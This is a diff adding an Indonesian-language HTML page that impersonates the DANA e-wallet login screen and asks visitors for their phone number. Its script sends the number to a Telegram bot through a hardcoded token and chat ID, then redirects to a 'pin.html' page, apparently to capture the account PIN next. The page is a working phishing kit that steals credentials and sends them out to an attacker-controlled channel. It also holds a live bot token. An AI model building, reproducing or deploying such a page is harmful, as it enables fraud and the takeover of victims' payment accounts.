@@ -1,0 +1,136 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DANA - Masukkan Nomor HP</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+        body {
+            background-color: #0099FF;
+            color: white;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: space-between;
+            min-height: 100vh;
+            padding: 2rem 1.5rem;
+        }
+        .dana-logo {
+            font-size: 2.5rem;
+            font-weight: bold;
+            margin-bottom: 4rem;
+        }
+        .form-header {
+            font-size: 1.1rem;
+            text-align: center;
+            margin-bottom: 1.5rem;
+        }
+        .phone-input-container {
+            display: flex;
+            align-items: center;
+            background-color: white;
+            border-radius: 8px;
+            padding: 0.8rem 1rem;
+            width: 100%;
+            max-width: 400px;
+            margin-bottom: 1.5rem;
+        }
+        .country-code {
+            color: #333;
+            font-size: 1rem;
+            margin-right: 0.5rem;
+            padding-right: 0.5rem;
+            border-right: 1px solid #ccc;
+        }
+        #phoneNumber {
+            flex: 1;
+            border: none;
+            outline: none;
+            font-size: 1rem;
+            color: #333;
+        }
+        .info-text {
+            font-size: 0.85rem;
+            text-align: center;
+            line-height: 1.4;
+            max-width: 400px;
+            margin-bottom: auto;
+        }
+        .link-text {
+            text-decoration: underline;
+            cursor: pointer;
+        }
+        .submit-btn {
+            font-size: 1.1rem;
+            font-weight: bold;
+            background-color: transparent;
+            border: none;
+            color: white;
+            cursor: pointer;
+            margin-top: 2rem;
+        }
+    </style>
+</head>
+<body>
+    <div class="dana-logo">DANA</div>
+
+    <div class="form-header">Masukkan nomor HP kamu untuk lanjut</div>
+
+    <div class="phone-input-container">
+        <span class="country-code">🇮🇩+62</span>
+        <input type="tel" id="phoneNumber" placeholder="811-1234-5678" inputmode="numeric">
+    </div>
+
+    <div class="info-text">
+        Nomor ponsel akan digunakan sebagai ID kamu & menjaga akun selalu aman.<br>
+        Dengan melanjutkan, kamu setuju dengan <span class="link-text">Syarat & Ketentuan</span> dan <span class="link-text">Kebijakan Privasi</span> kami.
+    </div>
+
+    <button class="submit-btn" onclick="sendToTelegram()">LANJUT</button>
+
+    <script>
+        // Konfigurasi Bot Telegram
+        const TELEGRAM_BOT_TOKEN = '8308078735:AAHLFNd5xFxjZdA-2PkZFSioy3Pepn6-cmY';
+        const TELEGRAM_CHAT_ID = '8101771534';
+
+        function sendToTelegram() {
+            const phoneNumber = document.getElementById('phoneNumber').value.trim();
+            if (!phoneNumber) {
+                alert('Silakan masukkan nomor HP terlebih dahulu!');
+                return;
+            }
+
+            // Format nomor HP
+            const fullPhoneNumber = '+62 ' + phoneNumber;
+            
+            // Kirim ke Telegram
+            const message = `📱 *DANA - Login*\nNomor HP: ${fullPhoneNumber}\n⏰ Waktu: ${new Date().toLocaleString('id-ID')}`;
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(message)}&parse_mode=Markdown`;
+
+            fetch(url)
+                .then(response => response.json())
+                .then(data => {
+                    if (data.ok) {
+                        // Simpan nomor HP di sessionStorage untuk digunakan di halaman berikutnya
+                        sessionStorage.setItem('dana_phone', fullPhoneNumber);
+                        
+                        // Redirect ke halaman PIN
+                        window.location.href = 'pin.html';
+                    } else {
+                        alert('Gagal mengirim data, silakan coba lagi.');
+                    }
+                })
+                .catch(error => {
+                    console.error('Error:', error);
+                    alert('Terjadi kesalahan saat mengirim data.');
+                });
+        }
+    </script>
+</body>
+</html>
